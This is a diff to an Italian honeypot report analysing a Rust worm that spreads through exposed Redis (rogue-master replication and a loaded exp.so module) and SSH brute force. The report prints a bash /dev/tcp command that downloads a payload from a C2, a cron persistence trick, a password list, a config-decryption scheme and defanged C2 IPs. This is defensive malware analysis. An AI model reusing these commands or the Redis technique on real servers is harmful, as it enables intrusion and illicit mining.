@@ -6,7 +6,7 @@ Catturato il 2026-12-09 (17:00–19:13 UTC) dal sensore Redis e SSH. I binari no
 1. Il client `43.135.1[.]48` invia `SLAVEOF <C2> <porta>`: il honeypot diventa replica e riceve un file via protocollo `PSYNC` (`redis-psync://`).
 2. Il file è `exp.so`, un modulo Redis; il comando `system.exec` che compare subito dopo nei log implica che sia stato caricato (`MODULE LOAD`, non visibile nei log).
 3. `system.exec bash -c "exec 6<>/dev/tcp/<C2>/<porta> && echo -n 'GET /linux' >&6 && cat 0<&6 > /tmp/<nome>"`: scarica il binario `linux` senza curl né wget, usando solo bash.
-4. In parallelo prova la persistenza: `set x "\n* * * * * <stessa riga>"` con `CONFIG SET dir` sulla cartella cron. La riga controlla ogni minuto con `ps | grep` che il processo (nome casuale di 10 caratteri) sia vivo, altrimenti riscarica ed esegue. All'eseguibile passa un argomento lungo, in codifica non decifrata (probabile configurazione cifrata, vedi sotto).
+4. In parallelo prova la persistenza: `set x "\n* * * * * <stessa riga>"` con `CONFIG SET dir` sulla cartella cron. La riga controlla ogni minuto con `ps | grep` che il processo (nome casuale di 10 caratteri) sia vivo, altrimenti riscarica ed esegue. All'eseguibile passa un argomento lungo, (configurazione cifrata, decifrata sotto).
 5. L'attaccante è `43.135.1[.]48` (408 eventi nel log). Altri client Redis (`54.86.87[.]30`, `36.137.113[.]226`) sono scanner senza campione.
 
 ## Campioni (25, 25 hash distinti)
@@ -43,7 +43,21 @@ Le porte sono del tipo 601xx: un'istanza per host. Non contattati.
   - **Diffusione:** brute force SSH con una lista incorporata di password comuni (`123456`, `admin`, `root123`, `P@55w0rd!`, `ubuntu@123` …); lettura di `~/.ssh/config`, `known_hosts` e `.bash_history` per trovare altri host; `scp` e `-i` per copiare se stesso; modulo `redis` con `system.exec "bash -c …"`.
   - **Cambio password:** `echo "" | chpasswd` / `sudo -S chpasswd` (la password è nella configurazione, non in chiaro).
   - **Altro:** `chmod 777 /tmp/`, `nohup bash -c "…"`, `GET /ip` per conoscere l'IP pubblico, aggiornamento autonomo (`app/update.rs`).
-  - **Configurazione:** cifrata (`common/enc.rs`); chiavi: `main_servers`, `exp_servers`, `reliable_nodes`, `self_conf`, `user_pass`, `moniotr_pass`. L'argomento lungo dei cron è presumibilmente questa configurazione. Non decifrata.
+  - **Configurazione:** cifrata (`common/enc.rs`); chiavi: `main_servers`, `exp_servers`, `reliable_nodes`, `self_conf`, `user_pass`, `moniotr_pass`. L'argomento lungo dei cron è questa configurazione (decifrata sotto).
+
+## Configurazione decifrata (`src/common/enc.rs`)
+Formato: `dati = cifrato || chiave (L byte) || 2 byte`, con `L = dati[-2] XOR dati[-1]` (9..30) e `out[i] = in[i] ^ k[i % L] ^ k[L-1-i % L]`. L'argomento dei cron è questo blocco in base64. Funzioni decompilate in `decompiled/worm_rust_enc_rs_funzioni.c` (decifratura `FUN_004cb4f6`, cifratura `FUN_004ddc88`); strumento `script/decifra_config_worm.py`.
+
+Tutti i 20 cron contengono la stessa lista di nodi, preceduta da una lettera: `A` in 16 cron, `M` in 4 (significato non determinato):
+
+```
+A 47.242.16[.]134:60147 47.83.139[.]186:60128 8.218.74[.]162:60123 8.218.26[.]127:60127 47.242.120[.]223:60125 203.57.109[.]214:60114 43.135.1[.]48:60122 8.218.171[.]146:60130 8.217.47[.]248:60109 47.242.113[.]239:60109
+```
+
+- 10 nodi distinti, non 6: oltre ai 6 C2 dei cron ci sono `43.135.1[.]48:60122` (è anche l'attaccante Redis), `8.218.171[.]146:60130`, `8.217.47[.]248:60109` e `47.242.113[.]239:60109`. `47.242.16[.]134:60147` compare due volte.
+- Il worm riceve dall'argomento l'elenco dei server a cui collegarsi; la rete è a più nodi su porte 601xx.
+- La logica di rete non è stata decompilata: il ruolo di ogni nodo (`main_servers`, `exp_servers`, `reliable_nodes`) non è determinato.
+
 
 ## Catena SSH (stesso giorno, altra origine)
 - `23.150.4[.]29` esegue `scp` di XMRig in `/usr/lib/.cache/.sysd` e della config in `/usr/lib/.cache/.sysd.json` (nome del processo `sysd`, `huge-pages` attivo, `donate-level` 1).
